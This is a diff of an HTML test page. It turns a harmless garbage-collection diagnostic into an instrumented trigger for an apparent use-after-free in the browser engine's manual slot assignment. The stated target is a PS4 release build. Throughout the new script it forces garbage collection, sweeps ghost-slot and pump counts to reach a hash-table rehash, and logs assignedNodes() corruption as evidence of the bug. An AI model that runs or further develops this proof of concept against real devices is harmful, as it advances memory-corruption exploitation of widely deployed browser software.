@@ -1,173 +1,198 @@
-
 <!DOCTYPE html>
-<html>
-<head>
 <meta charset="utf-8">
-<title>PS4 GC Diagnostic v2</title>
+<title>ManualSlotAssignment UAF — Instrumented V9</title>
 <style>
-body { font-family: Arial; margin: 12px; }
-button { padding: 10px; }
-pre { white-space: pre-wrap; }
+  body { font: 13px monospace; margin: 12px; }
+  pre  { white-space: pre-wrap; }
+  #stage { position: absolute; left: -9999px; }
 </style>
-</head>
 <body>
-
-<h3>PS4 GC Diagnostic v2</h3>
-<button onclick="runTest()">Run Test</button>
-<pre id="out">Ready.</pre>
+<button id="run">RUN INSTRUMENTED TEST V9</button>
+<pre id="log">Ready.</pre>
 <div id="stage"></div>
 
 <script>
-var out = document.getElementById("out");
-var stage = document.getElementById("stage");
+const $log = document.getElementById('log');
+function log(s) { $log.textContent += s + '\n'; }
 
-var plainRefs = [];
-var domRefs = [];
-
-var plainFinalized = 0;
-var domFinalized = 0;
-
-var plainRegistry = new FinalizationRegistry(function(value) {
-    plainFinalized++;
-});
-
-var domRegistry = new FinalizationRegistry(function(value) {
-    domFinalized++;
-});
-
-function log(s) {
-    out.textContent += s + "\n";
+/* ---------- GC helper: var i para ficar visível dentro de rec() ---------- */
+function jsGc() {
+  function rec(n, seed) {
+    if (n < 1) return {};
+    var t = { i: 'ab' + seed + (seed / 100000) };
+    t += 'foo';
+    return rec(n - 1, seed);
+  }
+  for (var i = 0; i < 10000; i++) rec(10, i);
 }
-
-function gc() {
-    function gcRec(n) {
-        if (n < 1)
-            return {};
-
-        var temp = { i: "ab" + i + (i / 100000) };
-        temp += "foo";
-        gcRec(n - 1);
-    }
-
-    for (var i = 0; i < 10000; i++)
-        gcRec(10);
-}
-
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
 function pressure() {
-    var blocks = [];
-
-    for (var i = 0; i < 1500; i++)
-        blocks.push(new Array(256).join("memory-pressure-" + i));
-
-    blocks = null;
+  const a = [];
+  for (let i = 0; i < 10000; i++) a.push({ n: i });
+  for (let j = 0; j < 100; j++) a.push(new Float64Array(1024));
+}
+async function fullgc(delay = 120) {
+  jsGc(); pressure();
+  await sleep(delay);
 }
 
-function createObjects() {
-    var i;
+/* ---------- Estado ---------- */
+const ghostRefs = [];
 
-    for (i = 0; i < 512; i++) {
-        var object = { index: i, data: "ordinary-object-" + i };
+function setup(ghosts, pumps, idx) {
+  const host = document.createElement('div');
+  host.style.cssText =
+    'display:block;position:relative;width:300px;height:35px;';
+  document.getElementById('stage').appendChild(host);
 
-        plainRefs.push(new WeakRef(object));
-        plainRegistry.register(object, i);
+  const shadowRoot = host.attachShadow({
+    mode: 'open',
+    slotAssignment: 'manual'
+  });
 
-        object = null;
-    }
+  const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
+  const otherSlot  = shadowRoot.appendChild(document.createElement('slot'));
+  const childA     = host.appendChild(document.createElement('span'));
+  const childB     = host.appendChild(document.createElement('span'));
 
-    log("512 ordinary objects created.");
+  childA.textContent = 'A-' + idx;
+  childB.textContent = 'B-' + idx;
+  targetSlot.assign(childA);
+  otherSlot.assign(childB);
 
-    var host = document.createElement("div");
-    stage.appendChild(host);
+  /* Ghost slots: cada par add+remove = 2 operações reais no m_slots. */
+  for (let i = 0; i < ghosts; ++i) {
+    const g = document.createElement('slot');
+    shadowRoot.appendChild(g);
+    ghostRefs.push(new WeakRef(g));
+    g.remove();
+  }
 
-    var root = host.attachShadow({
-        mode: "open",
-        slotAssignment: "manual"
-    });
-
-    for (i = 0; i < 512; i++) {
-        var slot = document.createElement("slot");
-
-        root.appendChild(slot);
-
-        // Create the ManualSlotAssignment cache entry.
-        slot.assignedNodes();
-
-        domRefs.push(new WeakRef(slot));
-        domRegistry.register(slot, i);
-
-        root.removeChild(slot);
-        slot = null;
-    }
-
-    stage.removeChild(host);
-    host = null;
-    root = null;
-
-    log("512 DOM slots created and removed.");
+  return { idx, ghosts, pumps, host, shadowRoot,
+           targetSlot, otherSlot, childA, childB };
 }
 
-function countAlive(refs) {
-    var alive = 0;
-    var dead = 0;
-
-    for (var i = 0; i < refs.length; i++) {
-        if (refs[i].deref())
-            alive++;
-        else
-            dead++;
-    }
-
-    return {
-        alive: alive,
-        dead: dead
-    };
+function countDead(refs) {
+  let dead = 0;
+  for (const r of refs) if (!r.deref()) dead++;
+  return dead;
 }
 
-function runTest() {
-    out.textContent = "";
-    stage.innerHTML = "";
+/* ---------- Trigger ---------- */
+function trigger(c) {
+  /* Fase 1: aproximar o contador do WeakHashMap do threshold.
+     Cada par add+remove incrementa o contador em 2 (set + remove reais).
+     O sweep de pumps em setup() cobre a faixa [ghosts, 3*ghosts], que
+     contém o ponto onde o próximo op cruza 2*table_size. */
+  for (let i = 0; i < c.pumps; i++) {
+    const s = c.shadowRoot.appendChild(document.createElement('slot'));
+    s.remove();
+  }
 
-    plainRefs = [];
-    domRefs = [];
+  /* Fase 2: assign() é a operação que pode cruzar o limiar DENTRO
+     de slotManualAssignmentDidChange. Timing isolado aqui. */
+  const replacement = document.createElement('span');
+  replacement.textContent = 'repl-' + c.idx;
+  c.host.appendChild(replacement);
 
-    plainFinalized = 0;
-    domFinalized = 0;
+  const t0 = performance.now();
+  c.targetSlot.assign(replacement);
+  const assignDt = performance.now() - t0;
 
-    log("Creating objects...");
-    createObjects();
+  /* Fase 3: consistência pós-trigger — melhor proxy sem ASan. */
+  const after      = c.targetSlot.assignedNodes();
+  const otherAfter = c.otherSlot.assignedNodes();
+  const afterOk    = (after.length === 1 && after[0] === replacement);
+  const otherOk    = (otherAfter.length === 1 && otherAfter[0] === c.childB);
 
-    var round = 0;
+  c.host.remove();
 
-    function observe() {
-        round++;
-
-        gc();
-        pressure();
-
-        setTimeout(function() {
-            var plain = countAlive(plainRefs);
-            var dom = countAlive(domRefs);
-
-            log("Round " + round);
-            log("Plain: alive " + plain.alive +
-                " | dead " + plain.dead +
-                " | finalized " + plainFinalized);
-
-            log("DOM: alive " + dom.alive +
-                " | dead " + dom.dead +
-                " | finalized " + domFinalized);
-
-            if (round < 20) {
-                observe();
-            } else {
-                log("TEST COMPLETED");
-            }
-        }, 500);
-    }
-
-    observe();
+  return {
+    assignDt, afterOk, otherOk,
+    afterLen: after.length, otherLen: otherAfter.length
+  };
 }
+
+/* ---------- Main ---------- */
+async function runTest() {
+  $log.textContent = '';
+  ghostRefs.length = 0;
+  document.getElementById('stage').innerHTML = '';
+
+  if (typeof WeakRef !== 'function' ||
+      !Element.prototype.attachShadow ||
+      !HTMLSlotElement.prototype.assign) {
+    log('ABORT: required APIs unavailable.');
+    return;
+  }
+
+  const tS0 = performance.now();
+  const cases = [];
+  let idx = 0;
+  for (let ghosts = 40; ghosts <= 140; ghosts += 10)
+    for (let pumps = ghosts; pumps <= ghosts * 3; ++pumps)
+      cases.push(setup(ghosts, pumps, idx++));
+  log(`[setup] ${cases.length} cases | ${ghostRefs.length} ghosts | ` +
+      `${(performance.now() - tS0).toFixed(1)}ms`);
+
+  log('[gc]');
+  let allCollected = false;
+  for (let r = 1; r <= 30; ++r) {
+    await fullgc(100);
+    const dead = countDead(ghostRefs);
+    log(`  round ${r}: dead ${dead}/${ghostRefs.length}`);
+    if (dead === ghostRefs.length) { allCollected = true; break; }
+  }
+  log(`[gc] allCollected=${allCollected}`);
+
+  document.body.offsetHeight;
+  log('[layout] forced');
+
+  log('[trigger]');
+  const assignTimes = [];
+  let corrupt = 0, otherCorrupt = 0, thrown = 0;
+
+  for (const c of cases) {
+    try {
+      const r = trigger(c);
+      assignTimes.push(r.assignDt);
+      if (!r.afterOk) {
+        corrupt++;
+        log(`  CORRUPT case=${c.idx} ghosts=${c.ghosts} pumps=${c.pumps} ` +
+            `assignedNodes.length=${r.afterLen} (expected 1)`);
+      }
+      if (!r.otherOk) {
+        otherCorrupt++;
+        log(`  CORRUPT-other case=${c.idx} length=${r.otherLen}`);
+      }
+    } catch (e) {
+      thrown++;
+      log(`  THROW case=${c.idx} ghosts=${c.ghosts} pumps=${c.pumps}: ${e}`);
+    }
+  }
+
+  const sorted = [...assignTimes].sort((a, b) => a - b);
+  const median = sorted[sorted.length >> 1] || 0;
+  const worst  = sorted[sorted.length - 1] || 0;
+  const ratio  = worst / (median || 1);
+
+  log(`[trigger] corrupted=${corrupt} otherCorrupted=${otherCorrupt} thrown=${thrown}`);
+  log(`  assignDt median=${median.toFixed(3)}ms worst=${worst.toFixed(3)}ms ratio=${ratio.toFixed(2)}x`);
+
+  if (corrupt || otherCorrupt || thrown) {
+    log('[RESULT] ANOMALY DETECTED — efeito JS-visível do UAF.');
+  } else if (ratio > 5) {
+    log('[RESULT] Sem corrupção direta, mas outlier de timing em assign() sugere ' +
+        'rehash dentro de slotManualAssignmentDidChange. Confirmar com ASan.');
+  } else {
+    log('[RESULT] Sem anomalia JS-visível. Em build release do PS4 sem ASan, ' +
+        'isso é ESPERADO mesmo com a vulnerabilidade presente.');
+  }
+
+  log('=== COMPLETE ===');
+}
+
+document.getElementById('run').onclick = () =>
+  runTest().catch(e => log('FATAL: ' + (e && e.stack || e)));
 </script>
-
 </body>
-</html>
